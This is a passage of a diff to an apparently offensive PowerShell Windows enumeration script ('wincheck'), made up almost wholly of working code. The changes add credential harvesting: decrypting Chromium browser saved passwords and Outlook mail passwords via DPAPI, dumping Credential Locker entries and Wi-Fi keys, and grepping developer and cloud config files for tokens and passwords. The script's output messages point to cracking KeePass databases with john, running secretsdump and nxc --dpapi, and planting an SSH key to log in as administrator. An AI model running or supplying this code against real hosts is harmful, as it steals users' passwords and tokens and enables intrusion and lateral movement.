+  @("$U\AppData\Roaming\Microsoft\SQL Server Management Studio\*\UserSettings.xml", 'SSMS settings: server names, logins and saved passwords (DPAPI of that user)', 0),
+  @("$U\AppData\Roaming\Microsoft\SQL Server Management Studio\*\SqlStudio.bin", 'SSMS saved logins (old format, DPAPI of that user)', 0),
+  @("$U\AppData\Roaming\Microsoft\Microsoft SQL Server\*\Tools\Shell\SqlStudio.bin", 'SSMS saved logins (old format, DPAPI of that user)', 0),
+  @("$U\AppData\Roaming\.purple\accounts.xml", 'Pidgin chat accounts (the passwords are clear text)', 1, 'Saved client password'),
+  @("$U\AppData\Roaming\rclone\rclone.conf", 'rclone remotes (a pass value is hidden with a key every rclone shares, a token is clear text)', 1, 'Cloud and dev CLI files'),
+  @("$U\.config\rclone\rclone.conf", 'rclone remotes (a pass value is hidden with a key every rclone shares, a token is clear text)', 1, 'Cloud and dev CLI files'),
+  @("$U\AppData\Roaming\Composer\auth.json", 'Composer logins and tokens', 1, 'Cloud and dev CLI files'), @("$U\.m2\settings.xml", 'Maven settings: repository logins', 1, 'Cloud and dev CLI files'),
+  @("$U\.m2\settings-security.xml", 'Maven master password (it opens the passwords of settings.xml)', 1, 'Cloud and dev CLI files'),
+  @("$U\.npmrc", 'npm registry token', 1, 'Cloud and dev CLI files'), @("$U\.pypirc", 'PyPI logins', 1, 'Cloud and dev CLI files'),
+  @("$U\AppData\Roaming\NuGet\NuGet.Config", 'NuGet sources (a ClearTextPassword value is a login)', 0),
+  @("$U\AppData\Roaming\Cyberduck\Bookmarks\*.duck", 'Cyberduck bookmarks: hosts and user names (their passwords are in Credential Manager, read above)', 0),
+  @("$SD\FTP Navigator\Ftplist.txt", 'FTP Navigator saved sites (weak password encoding)', 0),
+  @("$U\AppData\Roaming\Slack\storage\slack-workspaces", 'Slack workspaces of the user (the session cookie sits next to it in Cookies)', 0),
   @("$U\.aws\credentials", 'AWS access keys', 1, 'Cloud and dev CLI files'), @("$U\.azure\*.json", 'Azure CLI tokens', 0), @("$U\.kube\config", 'Kubernetes client config', 0),
   @("$U\.docker\config.json", 'Docker registry logins', 0), @("$U\.git-credentials", 'git credentials in clear text', 1, 'Cloud and dev CLI files'),
   @("$U\_netrc", 'netrc logins', 1, 'Cloud and dev CLI files'), @("$U\.netrc", 'netrc logins', 1, 'Cloud and dev CLI files'), @("$U\AppData\Roaming\postgresql\pgpass.conf", 'PostgreSQL passwords', 1, 'Cloud and dev CLI files'),
@@ -1600,6 +2182,16 @@ $spots = @(
   @("$env:ProgramFiles\Microsoft SQL Server\MSRS*\Reporting Services\ReportServer\rsreportserver.config", 'SSRS config: the report server database connection (DPAPI, machine key)', 0),
   @("$U\.ssh\*", 'SSH folder', 0)
 )
+# the lines of a small text file that hold a login: a value in a password, secret, token or key field, a login in a URL, a netrc or
+# pgpass line. A database or another binary file gives no lines
+$SPOTRX = '(?i)<(password|passwd|pass|pwd|secret|token|api_?key|ClearTextPassword|master)[^>]*>[^<]+<|(pass(word|wd)?|pwd|secret|token|_auth(Token)?|api_?key|aws_secret_access_key|aws_access_key_id|private_key)["'']?\s*[:=]\s*["'']?[^\s"'']|^\s*machine\s+\S+\s+login\s|://[^/:@\s]+:[^/:@\s]+@|^[^:#\s]+:(\d+|\*):[^:\s]+:[^:\s]+:\S'
+function SpotLines($p) {
+  $f = Get-Item -LiteralPath $p -Force -ErrorAction SilentlyContinue
+  if (-not $f -or $f.Length -gt 2mb -or $f.Name -match '(?i)\.(db|bin|sqlite|snt|dat|exe|dll|script)$|^(shadow|passwd)$') { return }
+  $h = @(Get-Content -LiteralPath $p -Encoding Byte -TotalCount 2 -ErrorAction SilentlyContinue)
+  if ($h.Count -eq 2 -and $h[0] -eq 0x53 -and $h[1] -eq 0x51) { return }
+  @(Sel $p $SPOTRX | Select-Object -First 6 | ForEach-Object { Cut $_.Line.Trim() 200 })
+}
 foreach ($sp in $spots) {
   $grp = @{}; $gord = @()
   foreach ($f in @(Files $sp[0])) {
@@ -1616,7 +2208,37 @@ foreach ($sp in $spots) {
   foreach ($k in $gord) {
     $own, $rd = $k.Split('|'); $rd = ($rd -eq 'True'); $fs = @($grp[$k])
     $t = "$($sp[1]): $($fs[0])$(if ($fs.Count -gt 1) { "  (and $($fs.Count - 1) more of $(if ($own) { $own } else { 'the same kind' }))" })$(if (-not $rd) { '  (no read access)' })"
-    if ($rd -and $sp[2] -and $own -ne $env:USERNAME) { Hi ($sp[3]) $t } elseif ($rd) { Mid $t } else { Det $t }
+    # a file this run can open says what is in it; the file is named as before when it holds no saved password or the mode allows no call
+    $lo = @(); if ($rd) { foreach ($x in $fs) { $lo += @(LootFile $x $own) } }
+    if ($lo.Count) { $lo }
+    elseif ($rd -and $sp[2] -and $own -ne $env:USERNAME) { Hi ($sp[3]) $t } elseif ($rd) { Mid $t } else { Det $t }
+    # a text file with logins is named with what it holds: its lines with a password, token or key (the first three files of the kind)
+    if ($rd -and -not $lo.Count) { $nx = 0; foreach ($x in $fs) { $sl = @(SpotLines $x); if ($sl.Count) { $nx++; if ($nx -gt 3) { break }; if ($fs.Count -gt 1) { Ind "${x}:" }; Ind $sl } } }
+    if ($rd -and $sp.Count -gt 4) { $nw = $sp[1] -replace ' \(.*$', ''; if ($own) { $nw = "$nw of $own" }; Need $nw $sp[4] }
+    # the .rdg files that the RDCMan settings name sit anywhere on the disk
+    if ($rd -and $sp[0] -like '*RDCMan.settings') { foreach ($x in $fs) { foreach ($m in [regex]::Matches([string]::Join(' ', @(Get-Content -LiteralPath $x)), '(?i)<item>([^<]+\.rdg)</item>')) { $rg = $m.Groups[1].Value; if (Test-Path -LiteralPath $rg) { $r2 = @(LootFile $rg $own); if ($r2.Count) { $r2 } else { Mid "RDCMan connection file named in ${x}: $rg" } } } } }
+  }
+}
+# saved logins of the Chromium browsers. A password is AES-GCM under a key that sits in the file Local State, wrapped with DPAPI of the user:
+# the profile of the account this shell runs as opens here, in an interactive logon. A profile of another user is named with what opens it
+$BROW = @(@('Chrome', "$U\AppData\Local\Google\Chrome\User Data"), @('Edge', "$U\AppData\Local\Microsoft\Edge\User Data"), @('Brave', "$U\AppData\Local\BraveSoftware\Brave-Browser\User Data"),
+  @('Chromium', "$U\AppData\Local\Chromium\User Data"), @('Vivaldi', "$U\AppData\Local\Vivaldi\User Data"), @('Opera', "$U\AppData\Roaming\Opera Software\Opera*"))
+foreach ($bw in $BROW) {
+  foreach ($f in @(Files @("$($bw[1])\*\Login Data", "$($bw[1])\Login Data"))) {
+    if ($f.Length -eq 0) { continue }
+    $own = Owner $f.FullName; $pdir = Split-Path -Parent $f.FullName
+    $lab = "$($bw[0]) saved logins$(if ($own) { " of $own" }) (profile $(Split-Path -Leaf $pdir))"
+    if (-not (Readable $f.FullName)) { Det "${lab}: $($f.FullName)  (no read access)"; continue }
+    if (-not $Full) { Mid "${lab}: $($f.FullName)  (not opened: ConstrainedLanguage allows no call that reads it. From a FullLanguage shell as that user wincheck prints the passwords)"; Need $lab 'wincheck again from a FullLanguage shell as that user'; continue }
+    $key = $null
+    if ($own -eq $env:USERNAME) { foreach ($ls in "$pdir\Local State", "$(Split-Path -Parent $pdir)\Local State") { if (Test-Path -LiteralPath $ls) { $key = ChromeKey $ls; break } } }
+    $rows = @(ChromeLogins $f.FullName $key)
+    $okr = @($rows | Where-Object { $_ -match '^ok\t' } | ForEach-Object { $x = "$_".Split("`t"); "$(Cut $x[1] 90) | $($x[2]) | $($x[3])" })
+    $nv = @($rows | Where-Object { $_ -match '^v20\t' }).Count; $nc = @($rows | Where-Object { $_ -match '^closed\t' }).Count
+    if ($okr.Count) { Hi 'Browser saved login' "${lab}: $($okr.Count) opened (site | user | password):"; IndCap $okr 12 }
+    if ($nc) { Mid "${lab}: $nc saved passwords in $($f.FullName), not opened: $(DpWhy $own)"; DpNeed $lab $own }
+    if ($nv) { Mid "${lab}: $nv saved passwords are bound to the browser program itself (prefix v20, Chrome and Edge 127 and newer): not opened by this script" }
+    if (-not $rows.Count) { Det "${lab}: $($f.FullName) holds no saved password" }
   }
 }
 if (-not $AdminFull) { $w = CanWrite "$env:ProgramData\ssh\administrators_authorized_keys"; if ((Test-Path "$env:ProgramData\ssh") -and $w) { Hi 'administrators_authorized_keys' "you can write $env:ProgramData\ssh\administrators_authorized_keys ($w): add your public key and ssh in as an administrator" } }
@@ -1629,7 +2251,7 @@ if ($Full -and [int]"$($cv.CurrentBuildNumber)" -ge 9200) {
   $vlt = $null; $verr = ''
   try { $ty = [Type]::GetType('Windows.Security.Credentials.PasswordVault, Windows.Security.Credentials, ContentType=WindowsRuntime'); $vlt = @(([Activator]::CreateInstance($ty)).RetrieveAll()) } catch { $verr = "$($_.Exception.Message)" }
   if ($vlt) { foreach ($c in $vlt) { try { $c.RetrievePassword() } catch { }; Hi 'Windows Vault' "Credential Locker (PasswordVault): $($c.Resource) user $($c.UserName) password $($c.Password)" } }
-  elseif ($verr -and $verr -notmatch '(?i)element not found|0x80070490') { NotRead 'the Credential Locker (UWP PasswordVault) of this user' 'it opens only in the desktop session of the user: an interactive shell or RunasCs.exe -l 2, then the HackTricks one-liner' }
+  elseif ($verr -and $verr -notmatch '(?i)element not found|0x80070490') { NotRead 'the Credential Locker (UWP PasswordVault) of this user' 'it opens only in the desktop session of the user: RDP in, or a RunasCs.exe -l 2 shell, and run wincheck there' }
 }
 # the text on the clipboard of this desktop session (session 0 has no clipboard)
 if ($script:Sess -ne 0 -and $Full) {
@@ -1641,14 +2263,63 @@ if (Test-Path -LiteralPath "$WIN\CCM\SCClient.exe") {
   Mid "SCCM client is installed ($WIN\CCM\SCClient.exe): its installs run as SYSTEM, and many installers load a DLL from a folder a user may write (DLL sideloading)"
   $cc = @(Get-ChildItem -LiteralPath "$WIN\ccmcache" -Force | Where-Object { $_.PSIsContainer }); if ($cc.Count) { Mid "SCCM cache you can read: $WIN\ccmcache ($($cc.Count) packages); installers and scripts there may hold credentials" }
   if (Test-Path -LiteralPath "$WIN\CCM\Logs") { Det "SCCM logs: $WIN\CCM\Logs" }
+  # the network access account: the client keeps its user name and password in WMI, under DPAPI of the machine
+  if ($AdminFull) { $naa = @(Get-WmiObject -Namespace 'root\ccm\policy\Machine\ActualConfig' -Class CCM_NetworkAccessAccount -ErrorAction SilentlyContinue); if ($naa.Count) { Mid "SCCM network access account: $($naa.Count) stored on this client (DPAPI of the machine). As admin: SharpDPAPI.exe SCCM prints its user name and password, a domain account"; Need 'the SCCM network access account' 'SharpDPAPI.exe SCCM (as admin)' } }
 }
-# browser history of every profile: the sites and intranet hosts a user visited (the saved logins are in the table above)
+# browser history and bookmarks of every profile: the sites and intranet hosts a user visited (the saved logins are read above)
 $bh = @(Files @("$U\AppData\Local\Google\Chrome\User Data\*\History", "$U\AppData\Local\Microsoft\Edge\User Data\*\History", "$U\AppData\Roaming\Mozilla\Firefox\Profiles\*\places.sqlite"))
 foreach ($f in $bh) { Det "browser history: $($f.FullName) (owner $(Owner $f.FullName)$(if (-not (Readable $f.FullName)) { ', no read access' }))" }
+$bmh = @()
+foreach ($f in @(Files @("$U\AppData\Local\Google\Chrome\User Data\*\Bookmarks", "$U\AppData\Local\Microsoft\Edge\User Data\*\Bookmarks"))) {
+  if (-not (Readable $f.FullName)) { continue }
+  foreach ($l in @(Sel $f.FullName '"url":\s*"(https?|ftp)://[^"/]+' | Select-Object -First 400)) { if ("$($l.Line)" -match '"url":\s*"((?:https?|ftp)://[^"/]+)') { $bmh += $matches[1].ToLower() } }
+}
+$bmh = @($bmh | Select-Object -Unique | Where-Object { $_ -notmatch '(?i)(microsoft|bing|google|msn|live|office|windows|youtube|facebook|twitter|linkedin|github|wikipedia|amazon|mozilla)\.' })
+if ($bmh.Count) { Inf "browser bookmarks, sites outside the well known ones: $((Cap $bmh 15) -join ', ')" }
+# addresses typed in Internet Explorer or in Explorer, and the files Office opened last: hosts and shares a scan may not have shown
+$tu = @(); foreach ($k in 'HKCU:\Software\Microsoft\Internet Explorer\TypedURLs', 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths') { $tpv = Get-ItemProperty -LiteralPath $k -ErrorAction SilentlyContinue; if ($tpv) { $tu += @($tpv.PSObject.Properties | Where-Object { $_.Name -match '^url\d+$' } | ForEach-Object { "$($_.Value)" }) } }
+$tu = @($tu | Where-Object { $_ -and $_ -notmatch '(?i)go\.microsoft\.com|^about:|msn\.com|bing\.com' } | Select-Object -Unique)
+if ($tu.Count) { Inf "addresses typed in Internet Explorer or Explorer: $((Cap $tu 12) -join ', ')" }
+$om = @(); foreach ($k in @(Get-Item -Path 'HKCU:\Software\Microsoft\Office\*\*\File MRU', 'HKCU:\Software\Microsoft\Office\*\*\User MRU\*\File MRU' -ErrorAction SilentlyContinue)) { $tpv = Get-ItemProperty -LiteralPath $k.PSPath -ErrorAction SilentlyContinue; if ($tpv) { $om += @($tpv.PSObject.Properties | Where-Object { $_.Name -match '^Item \d+$' } | ForEach-Object { "$($_.Value)" -replace '^\[.*\]\*', '' }) } }
+$om = @($om | Where-Object { $_ } | Select-Object -Unique)
+if ($om.Count) { $omu = @($om -match '^\\\\'); if ($omu.Count) { Inf "Office files this user opened from a share: $((Cap $omu 8) -join ', ')" }; Det "Office recent files: $((Cap $om 30) -join ', ')" }
+# attachments that Outlook opened are kept in a cache folder of the profile
+$oa = @(Files "$U\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\*\*")
+if ($oa.Count) { Mid "$($oa.Count) mail attachments that Outlook opened are still on the disk: $(Split-Path -Parent $oa[0].FullName)  (newest: $((Cap @($oa | Sort-Object LastWriteTime -Descending | ForEach-Object { $_.Name }) 6) -join ', '))" }
+# Outlook keeps the password of an IMAP, POP3, SMTP or HTTP mail account in its profile key, one byte and then a DPAPI blob of the user
+# a text value that Outlook keeps as bytes (UTF-16). Casts only, so it reads in ConstrainedLanguage too
+function RegTxt($v) { if ($v -isnot [byte[]]) { return "$v" }; $s = ''; for ($i = 0; $i -lt $v.Length - 1; $i += 2) { if ($v[$i + 1] -eq 0 -and $v[$i] -ge 32) { $s += [char]$v[$i] } }; $s }
+# (a path with a wildcard gives the keys that fit it, not their subkeys: the last \* names the account keys)
+foreach ($ok in @(Get-Item -Path 'HKCU:\Software\Microsoft\Office\*\Outlook\Profiles\*\9375CFF0413111d3B88A00104B2A6676\*', 'HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Windows Messaging Subsystem\Profiles\*\9375CFF0413111d3B88A00104B2A6676\*' -ErrorAction SilentlyContinue)) {
+  $p = Get-ItemProperty -LiteralPath $ok.PSPath -ErrorAction SilentlyContinue; if (-not $p) { continue }
+  foreach ($v in @($p.PSObject.Properties | Where-Object { $_.Name -match '(?i)^(IMAP|POP3|SMTP|HTTP) Password$' -and $_.Value -is [byte[]] })) {
+    $pfx = $v.Name -replace '(?i) Password$', ''; $bv = [byte[]]$v.Value; $pw = ''
+    if ($Full -and $bv.Length -gt 20) { $bb = New-Object byte[] ($bv.Length - 1); [Array]::Copy($bv, 1, $bb, 0, $bb.Length); $pw = TxtOf (Dpapi $bb $null) }
+    $acc = "Outlook mail account $(RegTxt $p.Email) ($pfx server $(RegTxt $p."$pfx Server"), user $(RegTxt $p."$pfx User"))"
+    if ($pw) { Hi 'Saved client password' "${acc}: password $pw" } else { Mid "${acc}: a saved password under DPAPI, not opened: $(if ($Full) { DpWhy '' } else { 'ConstrainedLanguage allows no call that opens it' })"; DpNeed $acc '' }
+  }
+}
 $dp = @(Files @("$U\AppData\Roaming\Microsoft\Credentials\*", "$U\AppData\Local\Microsoft\Credentials\*"))
-if ($dp.Count) { Mid "$($dp.Count) Credential Manager blobs (DPAPI). As the owner: SharpDPAPI.exe credentials, or LaZagne.exe windows. Owners: $(@($dp | ForEach-Object { Owner $_.FullName } | Sort-Object -Unique) -join ', ')" }
-# a profile line is indented ("    All User Profile : name"); a host without the WLAN service prints an error line instead
-$wf = @(); if (Test-Path 'HKLM:\SYSTEM\CurrentControlSet\Services\WlanSvc') { $wf = @(netsh wlan show profiles 2>$null | Where-Object { $_ -match '^\s+\S.*\s:\s+\S' }) }; if ($wf.Count) { Mid "$($wf.Count) WiFi profiles: netsh wlan show profile name=<name> key=clear" }
+if ($dp.Count) {
+  $dpo = @($dp | ForEach-Object { Owner $_.FullName } | Sort-Object -Unique); $dpx = @($dpo | Where-Object { $_ -and $_ -ne $env:USERNAME })
+  Mid "$($dp.Count) Credential Manager files (DPAPI) of $($dpo -join ', '). What Windows hands to this logon is printed at the start of this section. A saved domain password (Domain:target=) and the files of another user open with the DPAPI key of their owner: from Kali as an admin of this host, nxc smb <this host> -u <admin> -p <password> --dpapi"
+  if ($dpx.Count) { Need "the Credential Manager files of $($dpx -join ', ')" 'nxc smb <this host> -u <admin> -p <password> --dpapi from Kali, as an admin of this host' }
+}
+# a profile line is indented ("    All User Profile : name"); a host without the WLAN service prints an error line instead.
+# The key of a profile shows for an admin only: the line that "key=clear" adds to the output is the key, in every display language
+$wf = @(); if (Test-Path 'HKLM:\SYSTEM\CurrentControlSet\Services\WlanSvc') { $wf = @(netsh wlan show profiles 2>$null | Where-Object { $_ -match '^\s+\S.*\s:\s+\S' }) }
+if ($wf.Count) {
+  $wk = @()
+  if ($AdminFull) {
+    foreach ($l in @($wf | Select-Object -First 12)) {
+      $wn = ("$l" -replace '^.*?\s:\s+', '').Trim(); if (-not $wn) { continue }
+      $w0 = @(netsh wlan show profile "name=$wn" 2>$null); $w1 = @(netsh wlan show profile "name=$wn" key=clear 2>$null)
+      $kl = @($w1 | Where-Object { $w0 -notcontains $_ -and $_ -match '\s:\s+\S' }); if ($kl.Count) { $wk += "$wn | $(("$($kl[0])" -replace '^.*?\s:\s+', '').Trim())" }
+    }
+  }
+  if ($wk.Count) { Hi 'Wi-Fi key' "Wi-Fi keys saved on this host (network | key):"; Ind $wk }
+  else { Mid "$($wf.Count) WiFi profiles$(if (-not $AdminFull) { ' (the key shows for an admin: wincheck as admin prints it)' }): netsh wlan show profile name=<name> key=clear" }
+}
 $rb = @(Get-ChildItem -LiteralPath "$SD\`$Recycle.Bin" -Force -Recurse -ErrorAction SilentlyContinue | Where-Object { -not $_.PSIsContainer -and $_.Name -like '$R*' })
 if ($rb.Count) { Mid "$($rb.Count) deleted files in the Recycle Bin that you can read:"; Ind (Cap ($rb | Sort-Object LastWriteTime -Descending | ForEach-Object { "$($_.FullName)  ($($_.Length) bytes)" }) 8) }
 
@@ -1754,7 +2425,7 @@ if (-not $AdminFull) {
 if ($script:UCut) { Mid "the file list was cut in $script:UCut folders (limit: $DCAP files a folder, $TCAP in all): sections 9 and 10 do not see every file there. Look into the big folders by hand: dir /a /s /b <folder> | findstr /i `"pass cred secret config .kdbx .bak`"" }
 $N2 = 'id_(rsa|dsa|ecdsa|ed25519)|ntds\.dit|(sam|system|security|software)(\.(bak|old|sav|save|hiv|hive|copy))?'
 $E2 = 'pem|ppk|key|pfx|p12|jks|keystore|keytab|kdbx?|ovpn|gpg|pgp|asc|psafe3|rdg|cred|kirbi|ccache|vnc|dmp|vmem|hc|pk3'
-$N4 = 'web\.config|wp-config\.php|configuration\.php|config\.php|config\.inc\.php|settings\.php|localsettings\.php|\.env|\.env\.[^\\]*|appsettings[^\\]*\.json|connections\.xml|connectionstrings\.config|tomcat-users\.xml|credentials\.xml|sitemanager\.xml|recentservers\.xml|confcons\.xml|unattend[^\\]*\.xml|sysprep\.(inf|xml)|groups\.xml|database\.yml|application\.(properties|yml)|\.htpasswd|\.git-credentials|my\.ini|my\.cnf|hmailserver\.ini|nsclient\.ini|standalone\.xml|server\.xml|context\.xml|\.pgpass|pgpass\.conf|vnc\.ini|ultravnc\.ini|winscp\.ini|[^\\]*\.rdp|[^\\]*\.tfstate|[^\\]*\.tfvars|[^\\]*\.config\.bak|master\.key|hudson\.util\.secret|sitelist\.xml|openfire\.script|server\.config\.yaml|rsreportserver\.config|(services|scheduledtasks|datasources|printers|drives)\.xml|[^\\]*vnc[^\\]*\.(ini|txt|xml|c[^\\]*nf[^\\]*)|php\.ini|https?(-xampp)?\.conf|httpd(-xampp)?\.conf|[^\\]*config[^\\]*\.php|elasticsearch\.ya?ml|kibana\.ya?ml|anaconda-ks\.cfg|hostapd\.conf|rsyncd\.conf|cesi\.conf|supervisord\.conf|keepass\.config(\.xml)?|freesshdservice\.ini|setupinfo(\.bak)?|netsetup\.log|iis6\.log|(app|sec)event\.evt|default\.sav|rdcman\.settings|\.?[^\\]*_history|\.gitconfig|dockerfile|docker-compose\.ya?ml|accesstokens\.json|azureprofile\.json'
+$N4 = 'web\.config|wp-config\.php|configuration\.php|config\.php|config\.inc\.php|settings\.php|localsettings\.php|\.env|\.env\.[^\\]*|appsettings[^\\]*\.json|connections\.xml|connectionstrings\.config|tomcat-users\.xml|credentials\.xml|sitemanager\.xml|recentservers\.xml|confcons\.xml|unattend[^\\]*\.xml|sysprep\.(inf|xml)|groups\.xml|database\.yml|application\.(properties|yml)|\.htpasswd|\.git-credentials|my\.ini|my\.cnf|hmailserver\.ini|nsclient\.ini|standalone\.xml|server\.xml|context\.xml|\.pgpass|pgpass\.conf|vnc\.ini|ultravnc\.ini|winscp\.ini|[^\\]*\.rdp|[^\\]*\.tfstate|[^\\]*\.tfvars|[^\\]*\.config\.bak|master\.key|hudson\.util\.secret|sitelist\.xml|openfire\.script|server\.config\.yaml|rsreportserver\.config|(services|scheduledtasks|datasources|printers|drives)\.xml|[^\\]*vnc[^\\]*\.(ini|txt|xml|c[^\\]*nf[^\\]*)|php\.ini|https?(-xampp)?\.conf|httpd(-xampp)?\.conf|[^\\]*config[^\\]*\.php|elasticsearch\.ya?ml|kibana\.ya?ml|anaconda-ks\.cfg|hostapd\.conf|rsyncd\.conf|cesi\.conf|supervisord\.conf|keepass\.config(\.xml)?|freesshdservice\.ini|setupinfo(\.bak)?|netsetup\.log|iis6\.log|(app|sec)event\.evt|default\.sav|rdcman\.settings|\.?[^\\]*_history|\.gitconfig|dockerfile|docker-compose\.ya?ml|accesstokens\.json|azureprofile\.json|bootstrap\.ini|customsettings\.ini|variables\.dat|(running|startup)-config[^\\]*|[^\\]*-confg|credentials-config\.json|\.dbeaver-data-sources\.xml|wcx_ftp\.ini|mtputty\.xml|usersettings\.xml|sqlstudio\.bin|rclone\.conf|\.npmrc|\.pypirc|nuget\.config|settings-security\.xml|dbvis\.xml|sqlaliases[^\\]*\.xml|robo(mongo|3t)\.json|filezilla\.xml|ftplist\.txt'
 $E5 = 'bak|backup|old|orig|sav|save|zip|7z|rar|tar|tgz|gz|bz2|sql|vhdx?|vmdk|wim|bkf|dit'
 $E6 = 'sqlite3?|db|mdb|accdb|sdf|mdf'
 $E7 = 'pcap|pcapng|cap'
@@ -1840,7 +2511,8 @@ foreach ($c in @($cand | Sort-Object)) {
     if ($p -match '(?i)\.(pem|key|asc|gpg|pgp|ovpn|ppk)$' -or $p -match '(?i)\\id_(rsa|dsa|ecdsa|ed25519)$') {
       if (Sel $p 'PRIVATE KEY|PuTTY-User-Key-File' -Quiet) { if ($other) { Hi 'SSH private key' "private key you can read: $p (owner $own)" } else { Mid "private key: $p" } } else { $pub++; $shown-- }
     }
-    elseif ($p -match '(?i)\.kdbx?$') { Hi 'KeePass database' "KeePass database: $p  (keepass2john, then crack)" }
+    elseif ($p -match '(?i)\.kdbx?$') { Hi 'KeePass database' "KeePass database: $p  (keepass2john, then crack)"; Need "the KeePass database $p" 'on Kali: keepass2john <file> > hash.txt, then john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt' }
+    elseif ($p -match '(?i)\.rdg$') { $lo = @(LootFile $p $own); if ($lo.Count) { $lo } elseif ($script:Looted[$p.ToLower()] -eq 2) { $shown-- } else { Mid "$p  (an RDCMan connection file: hosts and user names; no saved password in it$(if (-not $Full) { ' was read: ConstrainedLanguage' }))" } }
     elseif ($p -match '(?i)\\ntds\.dit$') { Hi 'ntds.dit copy' "a copy of the domain database: $p ($($f.Length) bytes; with the SYSTEM hive: impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL)" }
     elseif ($p -match '(?i)\\(sam|system|security)(\.\w+)?$') {
       # a registry hive starts with the bytes "regf": a file that only has the name is not one
@@ -1859,7 +2531,11 @@ foreach ($c in @($cand | Sort-Object)) {
     if ($h.Count -eq 6 -and "$([char]$h[0])$([char]$h[1])$([char]$h[2])$([char]$h[3])$([char]$h[4])$([char]$h[5])" -eq 'SQLite') { Mid "$p  ($($f.Length) bytes)" } else { $nsq++; $shown-- }
   }
   elseif ($k -match '^4') {
-    $ls = @(Sel $p '(?i)(pass|pwd|secret|token|api_?key|connectionstring)[a-z_]*["'' ]*(=>|[:=,])' | Select-Object -First 6 | ForEach-Object { Cut $_.Line.Trim() 160 })
+    # a file that section 8 already opened is not named a second time; a file this run can open says what is in it
+    if ($script:Looted[$p.ToLower()] -eq 2) { $shown--; continue }
+    $lo = @(LootFile $p $own); if ($lo.Count) { $lo; continue }
+    # also a line of a Cisco config (enable secret 5 ..., username x secret 5 ...) and the machineKey of an ASP.NET site (it signs the ViewState)
+    $ls = @(Sel $p '(?i)(pass|pwd|secret|token|api_?key|connectionstring)[a-z_]*["'' ]*(=>|[:=,])|^\s*(enable|username\s+\S+)\s.*(secret|password)\s+\d\s+\S+|<machineKey\s[^>]*Key="[0-9A-Fa-f]{16,}' | Select-Object -First 6 | ForEach-Object { Cut $_.Line.Trim() 160 })
     if ($other) { Hi 'Password in a config file' "$p (owner $own)" } else { Mid "$p" }
     if ($ls.Count) { Ind $ls }
   }
@@ -1909,7 +2585,7 @@ foreach ($f in @(Files @("$WIN\Microsoft.NET\Framework*\v*\Config\web.config")))
 Sec '10. Password lines in scripts and configuration files'
 $Q = '["'']'
 $PWRX = "(db_?pass(word)?|password|passwd|pwd|secret|api_?key|auth_?token)$Q* *(=>|[:=]) *$Q*[^`"' ;,)<>]{4,}"
-$CMRX = "ConvertTo-SecureString\s+$Q[^`"']+$Q|net\s+use\s.*/user:\S+\s+\S+|cmdkey\s+/add\S*\s.*/pass|psexec\S*\s.*\s-p\s+\S+|plink\S*\s.*-pw\s+\S+|sqlcmd\s.*\s-P\s+\S+|schtasks\s.*/rp\s+\S+|wmic\s.*/password:\S+|sshpass\s+-p|://[^/:@\s`$]+:[^/:@\s`$]+@|(Password|Pwd)=[^;`"'\s<]{3,};|NetworkCredential\s*\(\s*$Q[^`"']+$Q\s*,\s*$Q[^`"']+$Q|<password>[^<]{3,}</password>|cpassword=`"[^`"]+`"|runas\s+/user:\S+\s.*\S|key=$Q[^`"']*(pass|pwd|secret)[^`"']*$Q\s+value=$Q[^`"']{3,}|<SS N=`"Password`">|Management\.Automation\.PSCredential"
+$CMRX = "ConvertTo-SecureString\s+$Q[^`"']+$Q|net\s+use\s.*/user:\S+\s+\S+|cmdkey\s+/add\S*\s.*/pass|psexec\S*\s.*\s-p\s+\S+|plink\S*\s.*-pw\s+\S+|sqlcmd\s.*\s-P\s+\S+|schtasks\s.*/rp\s+\S+|wmic\s.*/password:\S+|sshpass\s+-p|://[^/:@\s`$]+:[^/:@\s`$]+@|(Password|Pwd)=[^;`"'\s<]{3,};|NetworkCredential\s*\(\s*$Q[^`"']+$Q\s*,\s*$Q[^`"']+$Q|<password>[^<]{3,}</password>|cpassword=`"[^`"]+`"|runas\s+/user:\S+\s.*\S|key=$Q[^`"']*(pass|pwd|secret)[^`"']*$Q\s+value=$Q[^`"']{3,}|<SS N=`"Password`">|Management\.Automation\.PSCredential|(mysqli?_connect|new\s+mysqli|new\s+PDO|pymysql\.connect|psycopg2\.connect|pyodbc\.connect|mysql\.connector\.connect|DBI->connect)\s*\([^)]*$Q[^`"']+$Q\s*,\s*$Q[^`"']+$Q|(?-i:\bAKIA[0-9A-Z]{16}\b)|(?-i:\bxox[abprs]-[0-9A-Za-z-]{10,})|-----BEGIN [A-Z ]*PRIVATE KEY-----|^\s*(enable|username\s+\S+)\s.*(secret|password)\s+\d\s+\S+"
 $EXRX = "^\s*(#|//|;|REM\s|'|<!--|\*)|(=>|[:=])\s*$Q?(true|false|yes|no|none|null|nil|required|optional|password|passwd|\*+|x{3,}|changeme|your.?password.*|<.*>|\{.*\}|%.*%)$Q?\s*[,;)]?\s*`$|\`$_(POST|GET|REQUEST)|getenv|Read-Host|Get-Credential|<input|placeholder|PasswordChar|password(box|field|label|hint|reset|policy|length|strength|expir|age|history|complex)|(=>|[:=])\s*(\`$|args|params|request|self\.|this\.|config\.|options\.|settings\.|form\.|\w+\.Text|\w+\()"
 $CODE = '(?i)\.(ps1|psm1|py|php|cs|vb|js|ts|sh|pl|rb|java|asp|aspx|ashx|cshtml)$'
 $LIT = "(=>|[:=])\s*$Q[^`"'`$<>{} ]{4,}"
@@ -1919,7 +2595,8 @@ $dacc = @{}; $dord = @()
 $DOMRX = DomRx $nb $script:Domain
 # a SecureString that ConvertFrom-SecureString or Export-Clixml saved: a DPAPI blob in hex, it opens only for the account that made it, on this host
 $DPRX = '01000000d08c9ddf0115d1118c7a00c04fc297eb[0-9a-f]{64,}'
-$pats = @($PWRX, $CMRX, $DPRX); if ($DOMRX) { $pats += $DOMRX }
+# $DPB64: the same kind of blob as base64, the way a .NET program, RDCMan or SSMS keeps a password in its settings file
+$pats = @($PWRX, $CMRX, $DPRX, $DPB64); if ($DOMRX) { $pats += $DOMRX }
